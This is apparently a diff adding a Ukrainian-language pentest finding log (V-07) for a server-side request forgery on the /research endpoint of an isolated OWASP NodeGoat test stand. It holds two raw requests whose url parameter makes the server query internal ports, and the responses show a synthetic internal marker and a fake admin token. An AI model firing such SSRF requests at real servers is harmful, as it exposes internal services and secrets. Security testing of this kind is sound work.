@@ -1,0 +1,44 @@
+V-07. SSRF: запит сервера до внутрішніх служб (GET /research)
+Ціль: http://127.0.0.1:4000 (власний ізольований стенд)
+Час: 2026-12-10T15:08:14.455Z
+
+Запит 1 (внутрішня служба internal-api, недоступна ззовні):
+GET /research?symbol=x&url=http%3A%2F%2F127.0.0.1%3A8081%2F HTTP/1.1
+Host: 127.0.0.1:4000
+Cookie: connect.sid=s%3AMCV7V1…
+
+Відповідь 1:
+HTTP/1.1 200
+
+<h1>The following is the stock information you requested.</h1>
+
+
+
+service=internal-hr-api
+marker=INTERNAL-ONLY-7f3a
+note=synthetic data, stand only
+path=/x
+db_admin_token=SYNTHETIC-TOKEN-NOT-REAL
+
+
+Запит 2 (порт MongoDB):
+GET /research?symbol=&url=http%3A%2F%2F127.0.0.1%3A27017%2F HTTP/1.1
+Host: 127.0.0.1:4000
+Cookie: connect.sid=s%3AMCV7V1…
+
+Відповідь 2:
+HTTP/1.1 200
+
+<!DOCTYPE html>
+<html lang="en">
+
+<head>
+    <meta charset="utf-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <meta name="description" content="">
+    <meta name="author" content="">
+
+    <title>OWASP Node.js Goat Project</title>
+
+    <!-- Bootstrap core CSS -->
+
